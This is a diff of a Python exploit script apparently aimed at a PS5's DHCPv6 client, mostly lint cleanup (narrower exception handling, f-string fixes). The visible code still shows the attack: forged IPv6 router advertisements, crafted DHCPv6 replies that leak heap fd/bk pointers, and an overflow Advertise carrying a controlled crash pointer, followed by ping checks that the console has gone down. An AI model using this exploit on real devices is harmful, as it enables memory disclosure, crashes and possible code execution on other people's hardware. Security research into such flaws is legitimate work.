@@ -34,7 +34,6 @@ Then trigger "Test Internet Connection" on the PS5.
 """
 
 import argparse
-import os
 import select
 import socket
 import struct
@@ -113,34 +112,34 @@ def _resolve_scopeid_windows():
 
     # Method 1: get the %<id> from the link-local address
     for query in [
-        f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
-        f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}',
-        f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
-        f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'
+        (f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
+         f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'),
+        (f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
+         f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'),
     ]:
         try:
             r = subprocess.run(
                 ['powershell', '-Command', f'({query}).IPAddress'],
-                capture_output=True, text=True, timeout=5)
+                check=False, capture_output=True, text=True, timeout=5)
             addr = r.stdout.strip().split('\n')[0].strip()
             if addr and '%' in addr:
                 _scopeid = int(addr.split('%')[1])
                 return
-        except Exception:
+        except (OSError, subprocess.SubprocessError):
             continue
 
     # Method 2: query the IPv6 interface index directly
     try:
         r = subprocess.run(
             ['powershell', '-Command',
-             f'(Get-NetIPInterface -InterfaceIndex {_ifindex} '
-             f'-AddressFamily IPv6).ifIndex'],
-            capture_output=True, text=True, timeout=5)
+             (f'(Get-NetIPInterface -InterfaceIndex {_ifindex} '
+              f'-AddressFamily IPv6).ifIndex')],
+            check=False, capture_output=True, text=True, timeout=5)
         val = r.stdout.strip()
         if val:
             _scopeid = int(val)
             return
-    except Exception:
+    except (OSError, subprocess.SubprocessError):
         pass
 
     # Method 3: use getaddrinfo to resolve fe80::1%<ifname>
@@ -150,7 +149,7 @@ def _resolve_scopeid_windows():
         if infos:
             _scopeid = infos[0][4][3]  # (addr, port, flow, scopeid)
             return
-    except Exception:
+    except OSError:
         pass
 
     # Fallback: assume they match
@@ -174,12 +173,12 @@ def resolve_interface(iface, ifindex=None):
             try:
                 r = subprocess.run(
                     ['powershell', '-Command',
-                     f'(Get-NetAdapter | Where-Object InterfaceIndex '
-                     f'-eq {ifindex}).Name'],
-                    capture_output=True, text=True, timeout=5)
+                     (f'(Get-NetAdapter | Where-Object InterfaceIndex '
+                      f'-eq {ifindex}).Name')],
+                    check=False, capture_output=True, text=True, timeout=5)
                 name = r.stdout.strip()
                 _ifname = name if name else iface
-            except Exception:
+            except (OSError, subprocess.SubprocessError):
                 _ifname = iface
         else:
             _ifname = iface
@@ -188,11 +187,11 @@ def resolve_interface(iface, ifindex=None):
                 r = subprocess.run(
                     ['powershell', '-Command',
                      f'(Get-NetAdapter -Name "{iface}").InterfaceIndex'],
-                    capture_output=True, text=True, timeout=5)
+                    check=False, capture_output=True, text=True, timeout=5)
                 idx = r.stdout.strip()
                 if idx:
                     _ifindex = int(idx)
-            except Exception:
+            except (OSError, subprocess.SubprocessError):
                 pass
             if _ifindex is None:
                 # Try Python's if_nametoindex as fallback
@@ -203,7 +202,7 @@ def resolve_interface(iface, ifindex=None):
                         _ifindex = int(iface)
                     except ValueError:
                         print(f'[-] Cannot resolve interface "{iface}".')
-                        print(f'    Use --ifindex N (from Get-NetAdapter)')
+                        print('    Use --ifindex N (from Get-NetAdapter)')
                         sys.exit(1)
 
         # Resolve the IPv6 scope ID (may differ from InterfaceIndex)
@@ -216,7 +215,7 @@ def resolve_interface(iface, ifindex=None):
                 if i.get('index') == _ifindex or i.get('name') == _ifname:
                     _scapy_iface = i.get('name', _ifname)
                     break
-        except Exception:
+        except (ImportError, OSError):
             _scapy_iface = _ifname
 
         print(f'  [*] Interface: {_ifname} (index={_ifindex}, scopeid={_scopeid})')
@@ -238,29 +237,29 @@ def get_interface_ipv6():
         try:
             # Try by index first (reliable), fall back to alias
             for query in [
-                f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
-                f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}',
-                f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
-                f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'
+                (f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
+                 f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'),
+                (f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
+                 f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'),
             ]:
                 r = subprocess.run(
                     ['powershell', '-Command', f'({query}).IPAddress'],
-                    capture_output=True, text=True, timeout=5)
+                    check=False, capture_output=True, text=True, timeout=5)
                 addr = r.stdout.strip().split('\n')[0].strip()
                 if addr and addr.startswith('fe80'):
                     return addr
-        except Exception:
+        except (OSError, subprocess.SubprocessError):
             pass
     else:
         try:
             r = subprocess.run(
                 ['ip', '-6', 'addr', 'show', 'dev', _ifname, 'scope', 'link'],
-                capture_output=True, text=True, timeout=5)
+                check=False, capture_output=True, text=True, timeout=5)
             for line in r.stdout.split('\n'):
                 line = line.strip()
                 if line.startswith('inet6 '):
                     return line.split()[1].split('/')[0]
-        except Exception:
+        except (OSError, subprocess.SubprocessError):
             pass
     return None
 
@@ -275,11 +274,11 @@ def get_mac_address():
             try:
                 r = subprocess.run(
                     ['powershell', '-Command', query],
-                    capture_output=True, text=True, timeout=5)
+                    check=False, capture_output=True, text=True, timeout=5)
                 mac_str = r.stdout.strip().replace('-', ':')
                 if mac_str and len(mac_str) >= 17:
                     return bytes.fromhex(mac_str.replace(':', ''))
-            except Exception:
+            except (ValueError, OSError, subprocess.SubprocessError):
                 continue
         import uuid
         return uuid.getnode().to_bytes(6, 'big')
@@ -338,8 +337,12 @@ def send_ra():
     if IS_WINDOWS:
         try:
             from scapy.all import (
-                IPv6, ICMPv6ND_RA, ICMPv6NDOptPrefixInfo,
-                ICMPv6NDOptSrcLLAddr, sendp, Ether
+                Ether,
+                ICMPv6ND_RA,
+                ICMPv6NDOptPrefixInfo,
+                ICMPv6NDOptSrcLLAddr,
+                IPv6,
+                sendp,
             )
             pkt = (Ether(dst='33:33:00:00:00:01') /
                    IPv6(dst='ff02::1', hlim=255) /
@@ -355,7 +358,7 @@ def send_ra():
             print('[!] Scapy not installed — cannot send RA.')
             print('    pip install scapy  +  install Npcap from npcap.com')
             print('    Trigger "Test Internet Connection" anyway.')
-        except Exception as e:
+        except OSError as e:
             print(f'[!] RA send failed: {e}')
     else:
         try:
@@ -394,7 +397,7 @@ def wait_msg(sock, types, timeout=30):
             sock.settimeout(min(rem, 1.0))
             try:
                 data, addr = sock.recvfrom(4096)
-            except socket.timeout:
+            except TimeoutError:
                 continue
             except OSError:
                 continue
@@ -422,13 +425,13 @@ def ping_alive(ip, timeout=2):
         if IS_WINDOWS:
             r = subprocess.run(
                 ['ping', '-n', '1', '-w', str(timeout * 1000), ip],
-                capture_output=True, timeout=timeout + 2)
+                check=False, capture_output=True, timeout=timeout + 2)
         else:
             r = subprocess.run(
                 ['ping', '-c', '1', '-W', str(timeout), ip],
-                capture_output=True, timeout=timeout + 1)
+                check=False, capture_output=True, timeout=timeout + 1)
         return r.returncode == 0
-    except Exception:
+    except OSError:
         return False
 
 
@@ -513,18 +516,18 @@ def test_oob(sock, ifidx):
             bk_lo = struct.unpack('<I', struct.pack('>I', valid))[0]
             bk = (fd_hi << 32) | bk_lo
 
-            print(f'\n    *** NON-ZERO DATA LEAKED ***')
+            print('\n    *** NON-ZERO DATA LEAKED ***')
             print(f'    Reconstructed fd pointer: 0x{fd:016x}')
             print(f'    Reconstructed bk pointer: 0x{bk:016x}')
 
             if 0x800000000 <= fd <= 0x900000000:
-                print(f'    fd is in ASLR range — likely heap metadata!')
+                print('    fd is in ASLR range — likely heap metadata!')
             if 0x800000000 <= bk <= 0x900000000:
-                print(f'    bk is in ASLR range — likely heap metadata!')
+                print('    bk is in ASLR range — likely heap metadata!')
 
             leaks.append({'fd': fd, 'bk': bk, 'raw': leak_bytes})
         else:
-            print(f'    Leaked bytes are all zero (buffer may be fresh)')
+            print('    Leaked bytes are all zero (buffer may be fresh)')
             leaks.append({'fd': 0, 'bk': 0, 'raw': leak_bytes})
 
         reply = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
@@ -634,11 +637,11 @@ def test_overflow(sock, ifidx):
 
         pkt = craft_overflow_advertise(txid, cid, iaid)
         print(f'    Sending overflow Advertise ({len(pkt)} bytes, 9 DNS opts)')
-        print(f'    Crash pointer: 0x4141414142424242 (MOVBE-encoded)')
+        print('    Crash pointer: 0x4141414142424242 (MOVBE-encoded)')
         send_pkt(sock, pkt, src, ifidx)
 
         ping_target = f'{src.split("%")[0]}%{_ifname}'
-        print(f'    Monitoring system stability...')
+        print('    Monitoring system stability...')
         crashed = False
         for t in range(1, 21):
             time.sleep(1)
@@ -651,7 +654,7 @@ def test_overflow(sock, ifidx):
                 print(f'    System stopped responding at ~{t}s')
                 time.sleep(2)
                 if not ping_alive(ping_target, timeout=3):
-                    print(f'    Confirmed: system is down')
+                    print('    Confirmed: system is down')
                 break
 
         print(f'\n{"=" * 64}')
